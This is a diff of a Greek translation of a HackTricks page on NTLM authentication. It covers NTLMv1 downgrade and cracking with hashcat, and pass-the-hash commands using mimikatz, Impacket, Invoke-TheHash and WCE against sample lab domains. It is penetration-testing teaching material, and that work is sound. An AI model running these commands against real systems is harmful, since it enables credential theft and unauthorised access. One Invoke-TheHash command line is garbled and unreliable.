@@ -3,34 +3,34 @@
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## Βασικές πληροφορίες
+## <span class="translation-source-anchor" id="basic-information"></span>Βασικές πληροφορίες
 
-Σε περιβάλλοντα όπου χρησιμοποιούνται τα **Windows XP και Server 2003**, αξιοποιούνται hashes LM (Lan Manager), αν και είναι ευρέως γνωστό ότι μπορούν να παραβιαστούν εύκολα. Ένα συγκεκριμένο LM hash, το `AAD3B435B51404EEAAD3B435B51404EE`, υποδεικνύει ότι δεν χρησιμοποιείται LM και αντιστοιχεί στο hash μιας κενής συμβολοσειράς.
+Σε περιβάλλοντα όπου χρησιμοποιούνται τα **Windows XP και Server 2003** , αξιοποιούνται κατακερματισμοί LM (Lan Manager), αν και είναι ευρέως γνωστό ότι μπορούν να παραβιαστούν εύκολα. Ένας συγκεκριμένος κατακερματισμός LM, `AAD3B435B51404EEAAD3B435B51404EE`, υποδεικνύει ότι δεν χρησιμοποιείται το LM και αντιστοιχεί στον κατακερματισμό μιας κενής συμβολοσειράς.
 
-Από προεπιλογή, το πρωτόκολλο ελέγχου ταυτότητας **Kerberos** είναι η κύρια μέθοδος που χρησιμοποιείται. Το NTLM (NT LAN Manager) χρησιμοποιείται σε συγκεκριμένες περιπτώσεις: όταν δεν υπάρχει Active Directory ή domain, όταν το Kerberos δεν λειτουργεί λόγω εσφαλμένης ρύθμισης ή όταν επιχειρείται σύνδεση με διεύθυνση IP αντί για έγκυρο hostname.
+Από προεπιλογή, το πρωτόκολλο ελέγχου ταυτότητας **Kerberos** είναι η κύρια μέθοδος που χρησιμοποιείται. Το NTLM (NT LAN Manager) χρησιμοποιείται σε συγκεκριμένες περιπτώσεις: όταν δεν υπάρχει Active Directory ή τομέας, όταν το Kerberos δεν λειτουργεί λόγω εσφαλμένης ρύθμισης ή όταν επιχειρείται σύνδεση με διεύθυνση IP αντί για έγκυρο όνομα κεντρικού υπολογιστή.
 
 Η παρουσία της κεφαλίδας **"NTLMSSP"** στα πακέτα δικτύου υποδεικνύει διαδικασία ελέγχου ταυτότητας NTLM.
 
-Η υποστήριξη των πρωτοκόλλων ελέγχου ταυτότητας LM, NTLMv1 και NTLMv2 παρέχεται από ένα συγκεκριμένο DLL στη διαδρομή `%windir%\Windows\System32\msv1\_0.dll`.
+Η υποστήριξη των πρωτοκόλλων ελέγχου ταυτότητας LM, NTLMv1 και NTLMv2 παρέχεται από ένα συγκεκριμένο DLL στη θέση `%windir%\Windows\System32\msv1\_0.dll`.
 
 **Βασικά σημεία**:
 
-- Τα hashes LM είναι ευάλωτα και ένα κενό LM hash (`AAD3B435B51404EEAAD3B435B51404EE`) υποδεικνύει ότι δεν χρησιμοποιείται.
+- Οι κατακερματισμοί LM είναι ευάλωτοι, ενώ ένας κενός κατακερματισμός LM (`AAD3B435B51404EEAAD3B435B51404EE`) σημαίνει ότι δεν χρησιμοποιείται.
 - Το Kerberos είναι η προεπιλεγμένη μέθοδος ελέγχου ταυτότητας, ενώ το NTLM χρησιμοποιείται μόνο υπό ορισμένες συνθήκες.
 - Τα πακέτα ελέγχου ταυτότητας NTLM αναγνωρίζονται από την κεφαλίδα "NTLMSSP".
 - Τα πρωτόκολλα LM, NTLMv1 και NTLMv2 υποστηρίζονται από το αρχείο συστήματος `msv1\_0.dll`.
 
-## LM, NTLMv1 και NTLMv2
+## <span class="translation-source-anchor" id="lm-ntlmv1-and-ntlmv2"></span>LM, NTLMv1 και NTLMv2
 
 Μπορείτε να ελέγξετε και να ρυθμίσετε ποιο πρωτόκολλο θα χρησιμοποιείται:
 
-### GUI
+### <span class="translation-source-anchor" id="gui"></span>Γραφικό περιβάλλον χρήστη
 
-Εκτελέστε _secpol.msc_ -> Τοπικές πολιτικές -> Επιλογές ασφαλείας -> Ασφάλεια δικτύου: Επίπεδο ελέγχου ταυτότητας LAN Manager. Υπάρχουν 6 επίπεδα (από 0 έως 5).
+Εκτελέστε το _secpol.msc_ -> Τοπικές πολιτικές -> Επιλογές ασφαλείας -> Ασφάλεια δικτύου: Επίπεδο ελέγχου ταυτότητας LAN Manager. Υπάρχουν 6 επίπεδα (από 0 έως 5).
 
-![LM, NTLMv1 και NTLMv2 - GUI: Εκτελέστε secpol.msc - Τοπικές πολιτικές - Επιλογές ασφαλείας - Ασφάλεια δικτύου: Επίπεδο ελέγχου ταυτότητας LAN Manager. Υπάρχουν 6 επίπεδα (από 0 έως 5)](<../../images/image (919).png>)
+![LM, NTLMv1 και NTLMv2 - Γραφικό περιβάλλον χρήστη: Εκτελέστε το secpol.msc - Τοπικές πολιτικές - Επιλογές ασφαλείας - Ασφάλεια δικτύου: Επίπεδο ελέγχου ταυτότητας LAN Manager. Υπάρχουν 6 επίπεδα (από 0 έως 5)](<../../images/image (919).png>)
 
-### Registry
+### <span class="translation-source-anchor" id="registry"></span>Μητρώο
 
 Αυτό θα ορίσει το επίπεδο 5:
 
@@ -49,46 +49,46 @@ reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa\ /v lmcompatibilitylevel /t RE
 5 - Send NTLMv2 response only, refuse LM & NTLM
 ```
 
-## Βασικό σχήμα αυθεντικοποίησης NTLM τομέα
+## <span class="translation-source-anchor" id="basic-ntlm-domain-authentication-scheme"></span>Βασικό σχήμα ελέγχου ταυτότητας τομέα NTLM
 
 1. Ο **χρήστης** εισάγει τα **διαπιστευτήριά** του
-2. Το μηχάνημα-πελάτης **στέλνει ένα αίτημα αυθεντικοποίησης**, μαζί με το **όνομα τομέα** και το **όνομα χρήστη**
-3. Ο **server** στέλνει το **challenge**
-4. Ο **client κρυπτογραφεί** το **challenge** χρησιμοποιώντας ως κλειδί το hash του κωδικού πρόσβασης και το στέλνει ως απάντηση
-5. Ο **server στέλνει** στον **Domain Controller** το **όνομα τομέα, το όνομα χρήστη, το challenge και την απάντηση**. Αν **δεν** έχει ρυθμιστεί Active Directory ή το όνομα τομέα είναι ίδιο με το όνομα του server, τα διαπιστευτήρια **ελέγχονται τοπικά**.
-6. Ο **Domain Controller ελέγχει αν όλα είναι σωστά** και στέλνει τις πληροφορίες στον server
+2. Ο υπολογιστής-πελάτης **στέλνει ένα αίτημα ελέγχου ταυτότητας** , διαβιβάζοντας το **όνομα τομέα** και το **όνομα χρήστη**
+3. Ο **διακομιστής** στέλνει την **πρόκληση**
+4. Ο **πελάτης κρυπτογραφεί** την **πρόκληση** χρησιμοποιώντας ως κλειδί το hash του κωδικού πρόσβασης και τη στέλνει ως απάντηση
+5. Ο **διακομιστής στέλνει** στον **ελεγκτή τομέα** το **όνομα τομέα, το όνομα χρήστη, την πρόκληση και την απάντηση**. Αν **δεν** έχει ρυθμιστεί το Active Directory ή αν το όνομα τομέα είναι το όνομα του διακομιστή, τα διαπιστευτήρια **ελέγχονται τοπικά**.
+6. Ο **ελεγκτής τομέα ελέγχει αν όλα είναι σωστά** και στέλνει τις πληροφορίες στον διακομιστή
 
-Ο **server** και ο **Domain Controller** μπορούν να δημιουργήσουν ένα **Secure Channel** μέσω του server **Netlogon**, καθώς ο Domain Controller γνωρίζει τον κωδικό πρόσβασης του server (βρίσκεται στη βάση δεδομένων **NTDS.DIT**).
+Ο **διακομιστής** και ο **ελεγκτής τομέα** μπορούν να δημιουργήσουν ένα **ασφαλές κανάλι** μέσω του διακομιστή **Netlogon** , καθώς ο ελεγκτής τομέα γνωρίζει τον κωδικό πρόσβασης του διακομιστή (βρίσκεται στη βάση δεδομένων **NTDS.DIT** ).
 
-### Τοπικό σχήμα αυθεντικοποίησης NTLM
+### <span class="translation-source-anchor" id="local-ntlm-authentication-scheme"></span>Σχήμα τοπικής πιστοποίησης NTLM
 
-Η αυθεντικοποίηση γίνεται όπως αναφέρθηκε **παραπάνω, αλλά** ο **server** γνωρίζει το **hash του χρήστη** που προσπαθεί να αυθεντικοποιηθεί, το οποίο βρίσκεται στο αρχείο **SAM**. Έτσι, αντί να ρωτήσει τον Domain Controller, ο **server θα ελέγξει ο ίδιος** αν ο χρήστης μπορεί να αυθεντικοποιηθεί.
+Η πιστοποίηση είναι ίδια με αυτή που αναφέρθηκε **προηγουμένως, αλλά** ο **διακομιστής** γνωρίζει το **hash του χρήστη** που επιχειρεί να πιστοποιηθεί, μέσα στο αρχείο **SAM** . Έτσι, αντί να ρωτήσει τον ελεγκτή τομέα, ο **διακομιστής θα ελέγξει ο ίδιος** αν ο χρήστης μπορεί να πιστοποιηθεί.
 
-### Challenge NTLMv1
+### <span class="translation-source-anchor" id="ntlmv1-challenge"></span>Πρόκληση NTLMv1
 
-Το **μήκος του challenge είναι 8 bytes** και το **μήκος της απάντησης είναι 24 bytes**.
+Το **μήκος της πρόκλησης είναι 8 byte** και η **απάντηση έχει μήκος 24 byte** .
 
-Το **hash NT (16bytes)** χωρίζεται σε **3 τμήματα των 7bytes το καθένα** (7B + 7B + (2B+0x00\*5)): το **τελευταίο τμήμα συμπληρώνεται με μηδενικά**. Έπειτα, το **challenge** κρυπτογραφείται **ξεχωριστά** με κάθε τμήμα και τα **κρυπτογραφημένα** bytes που προκύπτουν **συνενώνονται**. Σύνολο: 8B + 8B + 8B = 24Bytes.
+Το **NT hash (16 byte)** διαιρείται σε **3 μέρη των 7 byte το καθένα** (7B + 7B + (2B+0x00\*5)): το **τελευταίο μέρος συμπληρώνεται με μηδενικά**. Στη συνέχεια, η **πρόκληση** **κρυπτογραφείται ξεχωριστά** με κάθε μέρος και τα **κρυπτογραφημένα** byte που προκύπτουν **συνενώνονται**. Σύνολο: 8B + 8B + 8B = 24Bytes.
 
 **Προβλήματα**:
 
 - Έλλειψη **τυχαιότητας**
-- Τα 3 τμήματα μπορούν να **δεχτούν ξεχωριστές επιθέσεις** για την εύρεση του NT hash
+- Τα 3 μέρη μπορούν να **δεχτούν επίθεση ξεχωριστά** για την εύρεση του NT hash
 - Το **DES μπορεί να παραβιαστεί**
-- Το κλειδί του 3ου τμήματος αποτελείται πάντα από **5 μηδενικά**.
-- Αν δοθεί το **ίδιο challenge**, η **απάντηση** θα είναι **ίδια**. Έτσι, μπορείς να δώσεις στο θύμα ως **challenge** τη συμβολοσειρά "**1122334455667788**" και να επιτεθείς στην απάντηση χρησιμοποιώντας **προϋπολογισμένους rainbow tables**.
+- Το 3ο κλειδί αποτελείται πάντα από **5 μηδενικά**.
+- Με την **ίδια πρόκληση** , η **απάντηση** θα είναι **ίδια**. Έτσι, μπορείτε να δώσετε στο θύμα ως **πρόκληση** τη συμβολοσειρά «**1122334455667788**» και να επιτεθείτε στην απάντηση χρησιμοποιώντας **προϋπολογισμένους πίνακες rainbow**.
 
-### Επίθεση NTLMv1
+### <span class="translation-source-anchor" id="ntlmv1-attack"></span>Επίθεση NTLMv1
 
-Η unconstrained delegation είναι λιγότερο συνηθισμένη σε σύγχρονα περιβάλλοντα, αλλά η δυνατότητα πρόσβασης σε μια υπηρεσία **Print Spooler** μπορεί και πάλι να αξιοποιηθεί για εξαναγκασμό αυθεντικοποίησης σε έναν τέτοιο host.
+Η μη περιορισμένη ανάθεση είναι λιγότερο συνηθισμένη στα σύγχρονα περιβάλλοντα, αλλά μια προσβάσιμη **υπηρεσία Print Spooler** μπορεί ακόμη να γίνει αντικείμενο κατάχρησης, ώστε να εξαναγκαστεί η πιστοποίηση σε έναν τέτοιο κεντρικό υπολογιστή.
 
-Μπορείς να αξιοποιήσεις κάποια διαπιστευτήρια/συνεδρίες που ήδη έχεις στο AD για να **ζητήσεις από τον εκτυπωτή να αυθεντικοποιηθεί** σε κάποιον **host υπό τον έλεγχό σου**. Έπειτα, χρησιμοποιώντας το `metasploit auxiliary/server/capture/smb` ή το `responder`, μπορείς να **ορίσεις το challenge αυθεντικοποίησης σε 1122334455667788**, να καταγράψεις την προσπάθεια αυθεντικοποίησης και, αν έγινε με **NTLMv1**, θα μπορέσεις να **το σπάσεις**.\
-Αν χρησιμοποιείς το `responder`, μπορείς να δοκιμάσεις να **χρησιμοποιήσεις το flag `--lm`** για να επιχειρήσεις **υποβάθμιση** της **αυθεντικοποίησης**.\
-_Σημείωση: για αυτή την τεχνική, η αυθεντικοποίηση πρέπει να γίνει με NTLMv1 (το NTLMv2 δεν είναι έγκυρο)._
+Θα μπορούσατε να εκμεταλλευτείτε ορισμένα διαπιστευτήρια/συνεδρίες που έχετε ήδη στο AD, για να **ζητήσετε από τον εκτυπωτή να πιστοποιηθεί** σε κάποιον **κεντρικό υπολογιστή υπό τον έλεγχό σας**. Στη συνέχεια, χρησιμοποιώντας το `metasploit auxiliary/server/capture/smb` ή το `responder`, μπορείτε να **ορίσετε την πρόκληση πιστοποίησης σε 1122334455667788**, να καταγράψετε την προσπάθεια πιστοποίησης και, αν έγινε με **NTLMv1** , θα μπορέσετε να **την αποκρυπτογραφήσετε**.\
+Αν χρησιμοποιείτε το `responder`, μπορείτε να δοκιμάσετε να **χρησιμοποιήσετε τη σημαία `--lm`** για να δοκιμάσετε να **υποβαθμίσετε** τον **έλεγχο ταυτότητας**.\
+_Σημειώστε ότι για αυτήν την τεχνική ο έλεγχος ταυτότητας πρέπει να πραγματοποιηθεί με χρήση NTLMv1 (το NTLMv2 δεν είναι έγκυρο)._
 
-Να θυμάσαι ότι ο εκτυπωτής θα χρησιμοποιήσει τον λογαριασμό υπολογιστή κατά την αυθεντικοποίηση, ενώ οι λογαριασμοί υπολογιστών χρησιμοποιούν **μεγάλους και τυχαίους κωδικούς πρόσβασης**, τους οποίους **πιθανότατα δεν θα μπορέσεις να σπάσεις** με κοινά **λεξικά**. Ωστόσο, η αυθεντικοποίηση **NTLMv1** **χρησιμοποιεί DES** ([περισσότερες πληροφορίες εδώ](#ntlmv1-challenge)), οπότε μπορείς να τη σπάσεις χρησιμοποιώντας υπηρεσίες ειδικά αφιερωμένες στο σπάσιμο του DES (για παράδειγμα, μπορείς να χρησιμοποιήσεις το [https://crack.sh/](https://crack.sh) ή το [https://ntlmv1.com/](https://ntlmv1.com)).
+Να θυμάστε ότι ο εκτυπωτής θα χρησιμοποιήσει τον λογαριασμό υπολογιστή κατά τον έλεγχο ταυτότητας και οι λογαριασμοί υπολογιστών χρησιμοποιούν **μεγάλους και τυχαίους κωδικούς πρόσβασης** , τους οποίους **πιθανότατα δεν θα μπορέσετε να σπάσετε** χρησιμοποιώντας συνήθη **λεξικά**. Όμως, ο έλεγχος ταυτότητας **NTLMv1** **χρησιμοποιεί DES** ([περισσότερες πληροφορίες εδώ](#ntlmv1-challenge)), οπότε, χρησιμοποιώντας υπηρεσίες ειδικά σχεδιασμένες για το σπάσιμο του DES, θα μπορέσετε να το σπάσετε (για παράδειγμα, μπορείτε να χρησιμοποιήσετε τις [https://crack.sh/](https://crack.sh) ή [https://ntlmv1.com/](https://ntlmv1.com)).
 
-### Επίθεση NTLMv1 με hashcat
+### <span class="translation-source-anchor" id="ntlmv1-attack-with-hashcat"></span>Επίθεση NTLMv1 με το hashcat
 
 Το NTLMv1 μπορεί επίσης να δεχτεί επίθεση με το [NTLMv1 Multi Tool](https://github.com/evilmog/ntlmv1-multi), το οποίο μετατρέπει τα καταγεγραμμένα μηνύματα NTLMv1 σε μορφές κατάλληλες για το Hashcat.<sup>[[1]](#references)</sup>
 
@@ -98,7 +98,7 @@ _Σημείωση: για αυτή την τεχνική, η αυθεντικο�
 python3 ntlmv1.py --ntlmv1 hashcat::DUSTIN-5AA37877:76365E2D142B5612980C67D057EB9EFEEE5EF6EB6FF6E04D:727B4E35F947129EA52B9CDEDAE86934BB23EF89F50FC595:1122334455667788
 ```
 
-θα παρήγαγε το παρακάτω:
+θα εμφάνιζε το παρακάτω:
 
 ```bash
 ['hashcat', '', 'DUSTIN-5AA37877', '76365E2D142B5612980C67D057EB9EFEEE5EF6EB6FF6E04D', '727B4E35F947129EA52B9CDEDAE86934BB23EF89F50FC595', '1122334455667788']
@@ -126,7 +126,7 @@ To Crack with crack.sh use the following token
 NTHASH:727B4E35F947129EA52B9CDEDAE86934BB23EF89F50FC595
 ```
 
-Δημιουργήστε ένα αρχείο με τα περιεχόμενα:
+Δημιουργήστε ένα αρχείο με το εξής περιεχόμενο:
 
 ```bash
 727B4E35F947129E:1122334455667788
@@ -139,7 +139,7 @@ A52B9CDEDAE86934:1122334455667788
 ./hashcat -m 14000 -a 3 -1 charsets/DES_full.charset --hex-charset hashes.txt ?1?1?1?1?1?1?1?1
 ```
 
-Σε αυτή την περίπτωση γνωρίζουμε ότι ο κωδικός πρόσβασης είναι password, οπότε θα κάνουμε cheat για λόγους επίδειξης:
+Σε αυτήν την περίπτωση γνωρίζουμε ότι ο κωδικός πρόσβασης είναι password, οπότε θα παρακάμψουμε τη διαδικασία για τις ανάγκες της επίδειξης:
 
 ```bash
 python ntlm-to-des.py --ntlm b4b9b02e6f09a9bd760f388b67351e2b
@@ -150,7 +150,7 @@ echo b55d6d04e67926>>des.cand
 echo bcba83e6895b9d>>des.cand
 ```
 
-Τώρα πρέπει να χρησιμοποιήσουμε τα hashcat-utilities για να μετατρέψουμε τα cracked des keys σε μέρη του NTLM hash:
+Τώρα πρέπει να χρησιμοποιήσουμε τα hashcat-utilities για να μετατρέψουμε τα κλειδιά DES που ανακτήθηκαν στα επιμέρους τμήματα του κατακερματισμού NTLM:
 
 ```bash
 ./hashcat-utils/src/deskey_to_ntlm.pl b55d6d05e7792753
@@ -160,7 +160,7 @@ b4b9b02e6f09a9 # this is part 1
 bd760f388b6700 # this is part 2
 ```
 
-Please paste the last part you want translated.
+Τέλος, το τελευταίο μέρος:
 
 ```bash
 ./hashcat-utils/src/ct3_to_ntlm.bin BB23EF89F50FC595 1122334455667788
@@ -168,56 +168,56 @@ Please paste the last part you want translated.
 586c # this is the last part
 ```
 
-Συνδύασέ τα:
+Συνδυάστε τα:
 
 ```bash
 NTHASH=b4b9b02e6f09a9bd760f388b6700586c
 ```
 
-### Πρόκληση NTLMv2
+### <span class="translation-source-anchor" id="ntlmv2-challenge"></span>Πρόκληση NTLMv2
 
-**Το μήκος της πρόκλησης είναι 8 bytes** και **αποστέλλονται 2 αποκρίσεις**: Η μία έχει μήκος **24 bytes** και το μήκος της **άλλης** είναι **μεταβλητό**.
+**Το μήκος της πρόκλησης είναι 8 byte** και **αποστέλλονται 2 αποκρίσεις**: Η μία έχει μήκος **24 byte** , ενώ το μήκος της **άλλης** είναι **μεταβλητό**.
 
-**Η πρώτη απόκριση** δημιουργείται με κρυπτογράφηση, μέσω **HMAC_MD5**, της **συμβολοσειράς** που αποτελείται από το **όνομα χρήστη και τον τομέα**, χρησιμοποιώντας ως **κλειδί** το **hash MD4** του **NT hash**. Στη συνέχεια, το **αποτέλεσμα** χρησιμοποιείται ως **κλειδί** για την κρυπτογράφηση, μέσω **HMAC_MD5**, της **πρόκλησης**. Σε αυτό προστίθεται μια πρόκληση πελάτη 8 bytes. Σύνολο: 24 B.
+**Η πρώτη απόκριση** δημιουργείται κρυπτογραφώντας με **HMAC_MD5** τη **συμβολοσειρά** που αποτελείται από τον **πελάτη και τον τομέα** και χρησιμοποιώντας ως **κλειδί** τον **κατακερματισμό MD4** του **κατακερματισμού NT**. Στη συνέχεια, το **αποτέλεσμα** θα χρησιμοποιηθεί ως **κλειδί** για την κρυπτογράφηση της **πρόκλησης** με **HMAC_MD5** . Σε αυτό **θα προστεθεί μια πρόκληση πελάτη 8 byte**. Σύνολο: 24 B.
 
-**Η δεύτερη απόκριση** δημιουργείται χρησιμοποιώντας **πολλαπλές τιμές** (μια νέα πρόκληση πελάτη, μια **χρονική σήμανση** για την αποτροπή **replay attacks**...)
+**Η δεύτερη απόκριση** δημιουργείται με τη χρήση **πολλών τιμών** (μιας νέας πρόκλησης πελάτη, μιας **χρονοσφραγίδας** για την αποτροπή **επιθέσεων επανάληψης**...)
 
-Αν έχετε ένα **PCAP που περιέχει μια επιτυχημένη ανταλλαγή ελέγχου ταυτότητας**, εξαγάγετε τον τομέα, το όνομα χρήστη, την πρόκληση του διακομιστή και την απόκριση NTLMv2, μορφοποιήστε την καταγραφή για το Hashcat και χρησιμοποιήστε τη λειτουργία `5600` για να επιχειρήσετε την ανάκτηση του κωδικού πρόσβασης. Ο αρχειοθετημένος πρακτικός οδηγός διατηρεί τη διαδικασία εξαγωγής των πεδίων των πακέτων, ενώ τα παραδείγματα του Hashcat ορίζουν την τρέχουσα αποδεκτή μορφή.<sup>[[2]](#references)[[7]](#references)</sup>
+Αν έχετε ένα **PCAP που περιέχει επιτυχημένη ανταλλαγή ελέγχου ταυτότητας**, εξαγάγετε τον τομέα, το όνομα χρήστη, την πρόκληση του διακομιστή και την απόκριση NTLMv2, μορφοποιήστε την καταγραφή για το Hashcat και χρησιμοποιήστε τη λειτουργία `5600` για να επιχειρήσετε την ανάκτηση του κωδικού πρόσβασης. Ο αρχειοθετημένος πρακτικός οδηγός διατηρεί τη διαδικασία εξαγωγής πεδίων πακέτων, ενώ τα παραδείγματα του Hashcat καθορίζουν την τρέχουσα αποδεκτή μορφή.<sup>[[2]](#references)[[7]](#references)</sup>
 
-## Pass-the-Hash
+## <span class="translation-source-anchor" id="pass-the-hash"></span>Μεταβίβαση κατακερματισμού
 
-**Μόλις έχετε το hash του θύματος**, μπορείτε να το χρησιμοποιήσετε για να το **πλαστοπροσωπήσετε**.\
-Πρέπει να χρησιμοποιήσετε ένα **εργαλείο** που θα **εκτελέσει** τον **έλεγχο ταυτότητας NTLM χρησιμοποιώντας** αυτό το **hash**, **ή** μπορείτε να δημιουργήσετε ένα νέο **sessionlogon** και να **εισαγάγετε** αυτό το **hash** στο **LSASS**, ώστε να χρησιμοποιείται αυτό το **hash** κάθε φορά που εκτελείται **έλεγχος ταυτότητας NTLM**. Αυτή είναι η τελευταία επιλογή που χρησιμοποιεί το mimikatz.
+**Μόλις αποκτήσετε το hash του θύματος**, μπορείτε να το χρησιμοποιήσετε για να το **παριστάνετε** .\
+Πρέπει να χρησιμοποιήσετε ένα **εργαλείο** που θα **εκτελέσει** τον **έλεγχο ταυτότητας NTLM χρησιμοποιώντας** αυτό το **hash**, **ή** μπορείτε να δημιουργήσετε ένα νέο **sessionlogon** και να **εισαγάγετε** αυτό το **hash** μέσα στο **LSASS**, ώστε κάθε φορά που **εκτελείται έλεγχος ταυτότητας NTLM**, να **χρησιμοποιείται αυτό το hash.** Αυτό κάνει η mimikatz.
 
-**Να θυμάστε ότι μπορείτε να εκτελέσετε επιθέσεις Pass-the-Hash και με λογαριασμούς υπολογιστών.**
+**Παρακαλούμε, να θυμάστε ότι μπορείτε να πραγματοποιήσετε επιθέσεις Pass-the-Hash και χρησιμοποιώντας λογαριασμούς υπολογιστών.**
 
 ### **Mimikatz**
 
-**Πρέπει να εκτελεστεί ως administrator**
+**Πρέπει να εκτελείται ως διαχειριστής**
 
 ```bash
 Invoke-Mimikatz -Command '"sekurlsa::pth /user:username /domain:domain.tld /ntlm:NTLMhash /run:powershell.exe"'
 ```
 
-Αυτό εκκινεί μια διεργασία με τον τρέχοντα τοπικό χρήστη, ενώ το LSASS συσχετίζει τα παρεχόμενα διαπιστευτήρια με τη σύνδεσή του σε εξερχόμενο δίκτυο. Στη συνέχεια, μπορείτε να αποκτήσετε πρόσβαση σε πόρους δικτύου ως ο παρεχόμενος χρήστης, όπως με το `runas /netonly`, χωρίς να γνωρίζετε τον κωδικό πρόσβασης σε απλό κείμενο.
+Αυτό εκκινεί μια διεργασία με τον τρέχοντα τοπικό χρήστη, ενώ το LSASS συσχετίζει τα παρεχόμενα διαπιστευτήρια με τη σύνδεσή του για εξερχόμενη πρόσβαση στο δίκτυο. Στη συνέχεια, μπορείτε να αποκτήσετε πρόσβαση σε πόρους δικτύου ως ο παρεχόμενος χρήστης, όπως και με το `runas /netonly`, χωρίς να γνωρίζετε τον κωδικό πρόσβασης σε απλό κείμενο.
 
-### Pass-the-Hash από Linux
+### <span class="translation-source-anchor" id="pass-the-hash-from-linux"></span>Pass-the-Hash από Linux
 
-Μπορείτε να αποκτήσετε code execution σε μηχανήματα Windows χρησιμοποιώντας Pass-the-Hash από Linux.\
+Μπορείτε να αποκτήσετε εκτέλεση κώδικα σε μηχανήματα Windows χρησιμοποιώντας Pass-the-Hash από Linux.\
 [**Δείτε πρακτικά παραδείγματα εκτέλεσης Pass-the-Hash με το Impacket PsExec.**](../lateral-movement/psexec-and-winexec.md#impacket-psexecpy-psexec-like)
 
-### Μεταγλωττισμένα εργαλεία Impacket για Windows
+### <span class="translation-source-anchor" id="impacket-windows-compiled-tools"></span>Μεταγλωττισμένα εργαλεία του Impacket για Windows
 
-Μπορείτε να κατεβάσετε [τα binaries του impacket για Windows εδώ](https://github.com/ropnop/impacket_static_binaries/releases/tag/0.9.21-dev-binaries).
+Μπορείτε να κατεβάσετε[ εδώ τα δυαδικά αρχεία του impacket για Windows](https://github.com/ropnop/impacket_static_binaries/releases/tag/0.9.21-dev-binaries).
 
 - **psexec_windows.exe** `C:\AD\MyTools\psexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.my.domain.local`
 - **wmiexec.exe** `wmiexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.dollarcorp.moneycorp.local`
-- **atexec.exe** (Σε αυτήν την περίπτωση πρέπει να καθορίσετε μια εντολή· τα cmd.exe και powershell.exe δεν είναι έγκυρα για την απόκτηση διαδραστικού shell)`C:\AD\MyTools\atexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.dollarcorp.moneycorp.local 'whoami'`
-- Υπάρχουν αρκετά ακόμη binaries του Impacket...
+- **atexec.exe** (Σε αυτήν την περίπτωση πρέπει να καθορίσετε μια εντολή· τα cmd.exe και powershell.exe δεν είναι έγκυρα για την απόκτηση διαδραστικού κελύφους)`C:\AD\MyTools\atexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.dollarcorp.moneycorp.local 'whoami'`
+- Υπάρχουν αρκετά ακόμη δυαδικά αρχεία του Impacket...
 
 ### Invoke-TheHash
 
-Μπορείτε να λάβετε τα scripts του powershell από εδώ: [https://github.com/Kevin-Robertson/Invoke-TheHash](https://github.com/Kevin-Robertson/Invoke-TheHash)<sup>[[3]](#references)</sup>
+Μπορείτε να λάβετε τα σενάρια PowerShell από εδώ: [https://github.com/Kevin-Robertson/Invoke-TheHash](https://github.com/Kevin-Robertson/Invoke-TheHash)<sup>[[3]](#references)</sup>
 
 #### Invoke-SMBExec
 
@@ -245,76 +245,76 @@ Invoke-SMBEnum -Domain dollarcorp.moneycorp.local -Username svcadmin -Hash b38ff
 
 #### Invoke-TheHash
 
-Αυτή η συνάρτηση συνδυάζει τις προηγούμενες λειτουργίες. Μπορείτε να περάσετε **πολλούς hosts**, να εξαιρέσετε επιλεγμένους στόχους και να επιλέξετε _SMBExec, WMIExec, SMBClient,_ ή _SMBEnum_. Αν επιλέξετε **SMBExec** ή **WMIExec** χωρίς παράμετρο _**Command**_, ελέγχει μόνο αν έχετε επαρκή δικαιώματα.
+Αυτή η συνάρτηση συνδυάζει τις προηγούμενες λειτουργίες. Μπορείτε να καθορίσετε **πολλούς κεντρικούς υπολογιστές**, να εξαιρέσετε επιλεγμένους στόχους και να επιλέξετε _SMBExec, WMIExec, SMBClient,_ ή _SMBEnum_. Αν επιλέξετε **SMBExec** ή **WMIExec** χωρίς παράμετρο _**Command**_ , απλώς ελέγχει αν έχετε επαρκή δικαιώματα.
 
 ```
 Invoke-TheHash -Type WMIExec -Target 192.168.100.0/24 -TargetExclude 192.168.100.50 -Username Administ -ty    h F6F38B793DB6A94BA04A52F1D3EE92F0
 ```
 
-### [Evil-WinRM Pass the Hash](../../network-services-pentesting/5985-5986-pentesting-winrm.md#using-evil-winrm)
+### <span class="translation-source-anchor" id="evil-winrm-pass-the-hash"></span>[Evil-WinRM: χρήση hash αντί κωδικού πρόσβασης](../../network-services-pentesting/5985-5986-pentesting-winrm.md#using-evil-winrm)
 
-### Windows Credentials Editor (WCE)
+### <span class="translation-source-anchor" id="windows-credentials-editor-wce"></span>Επεξεργαστής διαπιστευτηρίων των Windows (WCE)
 
 **Πρέπει να εκτελεστεί ως διαχειριστής**
 
-Αυτό το εργαλείο κάνει το ίδιο με το mimikatz (τροποποιεί τη μνήμη LSASS).
+Αυτό το εργαλείο κάνει το ίδιο πράγμα με το mimikatz (τροποποιεί τη μνήμη LSASS).
 
 ```
 wce.exe -s <username>:<domain>:<hash_lm>:<hash_nt>
 ```
 
-### Χειροκίνητη απομακρυσμένη εκτέλεση στα Windows με όνομα χρήστη και κωδικό πρόσβασης
+### <span class="translation-source-anchor" id="manual-windows-remote-execution-with-username-and-password"></span>Μη αυτόματη απομακρυσμένη εκτέλεση στα Windows με όνομα χρήστη και κωδικό πρόσβασης
 
 
 {{#ref}}
 ../lateral-movement/
 {{#endref}}
 
-## Εξαγωγή διαπιστευτηρίων από έναν Windows Host
+## <span class="translation-source-anchor" id="extracting-credentials-from-a-windows-host"></span>Εξαγωγή διαπιστευτηρίων από έναν κεντρικό υπολογιστή Windows
 
-Για περισσότερες πληροφορίες, δείτε το [**Stealing Windows Credentials**](../stealing-credentials/README.md).
+Για περισσότερες πληροφορίες, δείτε την ενότητα [**Κλοπή διαπιστευτηρίων των Windows**](../stealing-credentials/README.md).
 
-## Επίθεση Internal Monologue
+## <span class="translation-source-anchor" id="internal-monologue-attack"></span>Επίθεση Internal Monologue
 
